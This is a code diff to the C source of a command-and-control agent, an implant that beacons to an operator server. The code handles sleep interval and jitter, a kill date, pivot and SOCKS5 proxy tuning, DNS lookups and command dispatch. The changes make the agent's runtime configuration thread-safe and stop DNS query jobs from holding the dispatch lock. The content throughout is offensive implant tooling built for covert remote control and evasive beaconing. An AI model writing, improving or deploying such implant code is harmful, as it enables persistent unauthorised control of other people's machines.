@@ -216,11 +216,14 @@ static int agent_wait(const c2_agent_config *cfg, unsigned secs) {
 #define C2_DEFAULT_POLL_WINDOW 5
 
 static unsigned c2_poll_interval_seconds(const c2_agent_config *cfg) {
-  return c2_bt_interval(cfg != NULL ? cfg->poll_interval : 0);
+  int32_t v =
+      cfg != NULL ? __atomic_load_n(&cfg->poll_interval, __ATOMIC_RELAXED) : 0;
+  return c2_bt_interval(v);
 }
 
 static int32_t poll_jitter_percent(const c2_agent_config *cfg) {
-  return c2_bt_jitter(cfg != NULL ? cfg->jitter : 0);
+  int32_t v = cfg != NULL ? __atomic_load_n(&cfg->jitter, __ATOMIC_RELAXED) : 0;
+  return c2_bt_jitter(v);
 }
 
 static uint32_t poll_random_u32(const c2_crypto_backend *be) {
@@ -669,7 +672,7 @@ static void execute_rv(c2_agent_session *s, c2_memfile *mem,
 #endif /* C2_AGENT_ENABLE_RVVM */
 
 /* Set when the C2 must learn a changed poll profile from a check-in. */
-static int *g_need_checkin;
+static atomic_int *g_need_checkin;
 /* Live config, so a C2 command can retune beaconing without reconnecting. */
 static c2_agent_config *g_runtime_cfg;
 
@@ -705,8 +708,9 @@ static void run_set_sleep(const c2_str_list *cmd, obuf *out) {
   c2_cmd_pick_flag(cmd, "--interval", interval_text, sizeof(interval_text));
   c2_cmd_pick_flag(cmd, "--jitter", jitter_text, sizeof(jitter_text));
   int changed = 0;
-  long interval = g_runtime_cfg->poll_interval;
-  long jitter = g_runtime_cfg->jitter;
+  long interval =
+      __atomic_load_n(&g_runtime_cfg->poll_interval, __ATOMIC_RELAXED);
+  long jitter = __atomic_load_n(&g_runtime_cfg->jitter, __ATOMIC_RELAXED);
   if (interval_text[0] != '\0') {
     if (parse_sleep_value(interval_text, 1, 86400, &interval) != 0) {
       obuf_append_lit(out, "set_sleep: interval must be 1-86400\n");
@@ -726,10 +730,11 @@ static void run_set_sleep(const c2_str_list *cmd, obuf *out) {
         out, "usage: set_sleep --interval <1-86400> [--jitter <0-100>]\n");
     return;
   }
-  g_runtime_cfg->poll_interval = (int32_t)interval;
-  g_runtime_cfg->jitter = (int32_t)jitter;
+  __atomic_store_n(&g_runtime_cfg->poll_interval, (int32_t)interval,
+                   __ATOMIC_RELAXED);
+  __atomic_store_n(&g_runtime_cfg->jitter, (int32_t)jitter, __ATOMIC_RELAXED);
   if (g_need_checkin != NULL)
-    *g_need_checkin = 1;
+    atomic_store_explicit(g_need_checkin, 1, memory_order_release);
   obuf_printf(out, "profile updated: interval=%lds jitter=%ld%%\n", interval,
               jitter);
 }
@@ -757,14 +762,18 @@ static void run_proxy_tune(const c2_str_list *cmd, obuf *out) {
       return;
     }
     if (!g_pivot_tuned) {
-      g_saved_poll_interval = g_runtime_cfg->poll_interval;
-      g_saved_poll_window = g_runtime_cfg->poll_window;
+      g_saved_poll_interval =
+          __atomic_load_n(&g_runtime_cfg->poll_interval, __ATOMIC_RELAXED);
+      g_saved_poll_window =
+          __atomic_load_n(&g_runtime_cfg->poll_window, __ATOMIC_RELAXED);
       g_pivot_tuned = 1;
     }
-    g_runtime_cfg->poll_interval = (int32_t)interval;
-    g_runtime_cfg->poll_window = (int32_t)window;
+    __atomic_store_n(&g_runtime_cfg->poll_interval, (int32_t)interval,
+                     __ATOMIC_RELAXED);
+    __atomic_store_n(&g_runtime_cfg->poll_window, (int32_t)window,
+                     __ATOMIC_RELAXED);
     if (g_need_checkin != NULL)
-      *g_need_checkin = 1;
+      atomic_store_explicit(g_need_checkin, 1, memory_order_release);
     obuf_printf(out, "pivot profile active: interval=%lds window=%lds\n",
                 interval, window);
     return;
@@ -774,11 +783,13 @@ static void run_proxy_tune(const c2_str_list *cmd, obuf *out) {
       obuf_append_lit(out, "proxy_tune: pivot profile not active\n");
       return;
     }
-    g_runtime_cfg->poll_interval = g_saved_poll_interval;
-    g_runtime_cfg->poll_window = g_saved_poll_window;
+    __atomic_store_n(&g_runtime_cfg->poll_interval, g_saved_poll_interval,
+                     __ATOMIC_RELAXED);
+    __atomic_store_n(&g_runtime_cfg->poll_window, g_saved_poll_window,
+                     __ATOMIC_RELAXED);
     g_pivot_tuned = 0;
     if (g_need_checkin != NULL)
-      *g_need_checkin = 1;
+      atomic_store_explicit(g_need_checkin, 1, memory_order_release);
     obuf_append_lit(out, "pivot profile restored\n");
     return;
   }
@@ -1299,6 +1310,17 @@ fail:
   return NULL;
 }
 
+static int is_dns_query_cmd(const c2_str_list *cmd) {
+  if (cmd == NULL || cmd->count == 0)
+    return 0;
+  c2_str name = cmd->items[0];
+  if (name.ptr != NULL && name.len > 0 && name.ptr[0] == '!') {
+    name.ptr++;
+    name.len--;
+  }
+  return cmd_eq(name, "dns_query");
+}
+
 static void *job_worker(void *arg) {
   c2_job_ctx *job = (c2_job_ctx *)arg;
   if (job == NULL)
@@ -1309,13 +1331,25 @@ static void *job_worker(void *arg) {
   m.cmd_slice = job->cmd_slice;
 
   obuf out = {0};
-  while (
-      atomic_flag_test_and_set_explicit(&g_dispatch_lock, memory_order_acquire))
-    ;
-  dispatch(&m, job->s, job->mem, &out);
-  (void)c2_session_send_result(job->s, job->msg, m.job_id, &m.cmd_slice,
-                               (const uint8_t *)out.p, out.len);
-  atomic_flag_clear_explicit(&g_dispatch_lock, memory_order_release);
+  if (is_dns_query_cmd(&m.cmd_slice)) {
+    /* Network-only DNS lookups must not hold the dispatch spinlock across
+     * blocking UDP/DoH I/O while parallel SOCKS5 queries arrive. */
+    run_dns_query(&m.cmd_slice, &out);
+    while (atomic_flag_test_and_set_explicit(&g_dispatch_lock,
+                                             memory_order_acquire))
+      ;
+    (void)c2_session_send_result(job->s, job->msg, m.job_id, &m.cmd_slice,
+                                 (const uint8_t *)out.p, out.len);
+    atomic_flag_clear_explicit(&g_dispatch_lock, memory_order_release);
+  } else {
+    while (atomic_flag_test_and_set_explicit(&g_dispatch_lock,
+                                             memory_order_acquire))
+      ;
+    dispatch(&m, job->s, job->mem, &out);
+    (void)c2_session_send_result(job->s, job->msg, m.job_id, &m.cmd_slice,
+                                 (const uint8_t *)out.p, out.len);
+    atomic_flag_clear_explicit(&g_dispatch_lock, memory_order_release);
+  }
 
   free(out.p);
   job_free(job);
@@ -1436,7 +1470,7 @@ static int agent_run(void) {
    * means an idle agent closes the tunnel and masks instead of being pinned
    * by the C2's 35-70s HTTP long-poll. Commands issued while it sleeps are
    * queued by the C2 and delivered by the next hello. */
-  int need_checkin = 1;
+  atomic_int need_checkin = 1;
   unsigned failures = 0;
   g_need_checkin = &need_checkin;
   unsigned initial_delay = c2_initial_delay_seconds(be, &cfg);
@@ -1457,15 +1491,15 @@ static int agent_run(void) {
       TRACE("[agent] kill date reached, exiting\n");
       return 0;
     }
-    if (need_checkin) {
+    if (atomic_load_explicit(&need_checkin, memory_order_acquire)) {
       /* Every agent decides its own removal deadline. The C2 never probes it
        * while the agent sleeps; it keeps the record until this deadline. It is
        * recomputed from the current profile so a pivot tuning is reported. */
       {
         int64_t grace = cfg.offline_grace;
         if (grace <= 0) {
-          int32_t window =
-              cfg.poll_window > 0 ? cfg.poll_window : C2_DEFAULT_POLL_WINDOW;
+          int32_t pw = __atomic_load_n(&cfg.poll_window, __ATOMIC_RELAXED);
+          int32_t window = pw > 0 ? pw : C2_DEFAULT_POLL_WINDOW;
           unsigned interval = c2_poll_interval_seconds(&cfg);
           grace = (int64_t)interval + window + interval / 2;
         }
@@ -1480,7 +1514,7 @@ static int agent_run(void) {
         continue;
       }
       TRACE("[agent] checkin ok\n");
-      need_checkin = 0;
+      atomic_store_explicit(&need_checkin, 0, memory_order_release);
       failures = 0;
       if (agent_kill_date_reached(&cfg))
         return 0;
@@ -1490,7 +1524,7 @@ static int agent_run(void) {
     if ((st = c2_session_open_route(&s, cfg.routes.msg, c2_str_lit(""),
                                     &msg)) != C2_OK) {
       TRACE("[agent] msg route open failed: %d\n", st);
-      need_checkin = 1;
+      atomic_store_explicit(&need_checkin, 1, memory_order_release);
       failures++;
       if (!agent_wait(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures)))
         return 0;
@@ -1499,7 +1533,7 @@ static int agent_run(void) {
     if ((st = c2_session_hello(&s, &msg, 1)) != C2_OK) {
       TRACE("[agent] hello failed: %d\n", st);
       c2_secureconn_close(&msg);
-      need_checkin = 1;
+      atomic_store_explicit(&need_checkin, 1, memory_order_release);
       failures++;
       if (!agent_wait(&cfg, c2_backoff_sleep_seconds(be, &cfg, failures)))
         return 0;
@@ -1567,7 +1601,7 @@ static int agent_run(void) {
     c2_secureconn_close(&msg);
     unsigned sleep_secs;
     if (tunnel_failed) {
-      need_checkin = 1;
+      atomic_store_explicit(&need_checkin, 1, memory_order_release);
       failures++;
       sleep_secs = c2_backoff_sleep_seconds(be, &cfg, failures);
     } else {
